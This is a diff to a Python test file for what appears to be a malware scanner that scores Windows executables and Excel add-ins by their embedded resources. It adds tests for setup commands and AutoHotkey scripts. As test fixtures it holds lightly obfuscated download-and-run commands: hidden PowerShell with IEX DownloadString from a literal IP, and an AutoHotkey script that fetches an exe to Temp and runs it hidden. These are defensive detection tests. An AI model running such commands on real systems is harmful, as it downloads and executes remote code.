@@ -17,10 +17,10 @@ CORE = 'C:\\Users\\example\\AppData\\Local\\Discord\\app-1.0.9\\modules\\discord
 def program(items):
     """A program with nothing but resources. items: [(type, name, contents)]"""
     va, head = 0x1000, 0x400
-    kinds = list(dict.fromkeys(x[0] for x in items))
+    kinds = sorted(dict.fromkeys(x[0] for x in items), key=lambda k: isinstance(k, int))
     size = 16 + 8 * len(kinds) + sum(16 + 8 * sum(x[0] == k for x in items) for k in kinds) + len(items) * (24 + 16)
     texts, tail = {}, b''
-    for s in kinds + [x[1] for x in items]:
+    for s in [k for k in kinds if isinstance(k, str)] + [x[1] for x in items]:
         texts[s] = size + len(tail)
         tail += struct.pack('<H', len(s)) + s.encode('utf-16-le')
     body = size + len(tail)
@@ -28,9 +28,9 @@ def program(items):
     at2 = 16 + 8 * len(kinds)
     at3 = at2 + sum(16 + 8 * sum(x[0] == k for x in items) for k in kinds)
     at4, n = at3 + 24 * len(items), 0
-    top = struct.pack('<IIHHHH', 0, 0, 0, 0, len(kinds), 0)
+    top = struct.pack('<IIHHHH', 0, 0, 0, 0, sum(isinstance(k, str) for k in kinds), sum(isinstance(k, int) for k in kinds))
     for k in kinds:
-        top += struct.pack('<II', 0x80000000 | texts[k], 0x80000000 | at2 + len(second))
+        top += struct.pack('<II', k if isinstance(k, int) else 0x80000000 | texts[k], 0x80000000 | at2 + len(second))
         mine = [x for x in items if x[0] == k]
         second += struct.pack('<IIHHHH', 0, 0, 0, 0, len(mine), 0)
         for _, name, contents in mine:
@@ -79,6 +79,21 @@ class AddIns(unittest.TestCase):
         script = P('<DnaLibrary><![CDATA[ Shell("power~~shell -w hid~~den -c I~~EX (New-Object Net.Web~~Client).Down~~loadString(\'http://45.83.12.9/a\')") ]]></DnaLibrary>').encode()
         plain = rate('prices.xll', program([('SOURCE', 'A', b'public class A { }')]))[0]
         self.assertGreater(rate('prices.xll', program([('SOURCE_LZMA', 'A', lzma.compress(script, lzma.FORMAT_ALONE))]))[0], plain)
+
+    def test_what_a_program_is_told(self):
+        data = program([(10, 'RUNPROGRAM', b'setup.exe /q\0'), (10, 'POSTRUNPROGRAM', b'<None>\0'), (10, '>AUTOHOTKEY SCRIPT<', b'; <COMPILER: v1.1>\nMsgBox a'), ('ICON', 'A', b'1234')])
+        self.assertEqual(A.told(data, E.resource_part(data)), (['setup.exe /q'], [b'; <COMPILER: v1.1>\nMsgBox a']))
+
+    def test_the_command_of_a_setup(self):
+        bad = P('power~~shell -w hid~~den -c I~~EX(New-Object Net.Web~~Client).Down~~loadString(\'http://45.83.12.9/a\')').encode()
+        self.assertGreaterEqual(rate('a.exe', program([(10, 'RUNPROGRAM', bad + b'\0')]))[0], 45)
+        for fine in (b'"dxwsetup.exe" /windowsupdate', b'cmd /c install.bat', P('power~~shell.exe -ExecutionPolicy Bypass -File install.ps1').encode()):
+            self.assertNotIn('setup that runs', ' '.join(rate('a.exe', program([(10, 'RUNPROGRAM', fine + b'\0')]))[1]))
+
+    def test_the_script_of_a_program(self):
+        bad = P('#NoTrayIcon\nUrlDown~~loadToFile, http://45.83.12.9/a.exe, %A_Temp%\\a.exe\nR~~un, %A_Temp%\\a.exe,, Hide\n').encode()
+        fine = rate('a.exe', program([(10, '>AUTOHOTKEY SCRIPT<', b'#Persistent\n^!n::Run, notepad.exe\nreturn\n')]))[0]
+        self.assertGreaterEqual(rate('a.exe', program([(10, '>AUTOHOTKEY SCRIPT<', bad)]))[0], max(45, fine + 20))
 
     def test_damaged_ones(self):
         data = program([('ASSEMBLY_LZMA', 'PAY', b'no such packing')])
